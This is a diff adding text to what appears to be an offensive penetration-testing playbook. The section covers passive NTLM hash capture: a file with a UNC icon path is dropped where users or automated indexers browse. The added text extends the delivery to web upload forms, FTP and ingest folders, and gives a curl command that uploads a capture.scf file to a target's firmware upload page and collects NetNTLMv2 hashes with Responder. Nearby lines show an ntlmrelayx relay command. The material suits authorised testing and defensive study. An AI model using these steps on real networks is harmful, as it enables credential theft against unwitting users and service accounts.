@@ -3641,7 +3641,15 @@ impacket-ntlmrelayx -tf relay_targets.txt -smb2support -c 'whoami'
 
 ### 11.7 Passive Coercion via File Drop on Writable SMB Share
 
-When you have write access to an SMB share that domain users browse, drop a file whose icon path is a UNC to your listener. Explorer fetches the icon when the folder renders — no click required — leaking NetNTLMv2 from any user who opens the folder. Unlike Phase 11.1-11.5 (active RPC coercion), this is passive — you wait for users to walk into the trap.
+When you have write access to an SMB share that domain users browse, drop a file whose icon path is a UNC to your listener. Explorer fetches the icon when the folder renders — no click required — leaking NetNTLMv2 from any user who opens the folder. Unlike Phase 11.1-11.5 (active RPC coercion), this is passive — you wait for users to walk into the trap. Works on standalone (WORKGROUP) hosts too, not just domain members — the victim is whatever identity opens the folder.
+
+> **The drop does not need SMB write.** Any primitive that lands a file in a browsed directory works: a web upload form that saves to a share ("upload firmware to our file share"), an FTP dir outside the web root, a mail/scan/ingest folder. When the review is automated (an indexer, AV, or "testing team" scheduled task), the trap fires within seconds of upload and the leaked identity is a service account, not a human.
+>
+> ```bash
+> # Same @capture.scf, delivered through an authenticated web upload instead of smbclient put
+> curl -s -u <webuser>:<webpass> -F "printers=x" -F "firmware=@@capture.scf;type=application/octet-stream" http://<TARGET>/fw_up.php
+> # Then watch Responder — NetNTLMv2 arrives on the next folder render
+> ```
 
 ```bash
 # Discover writable directories on a mounted share
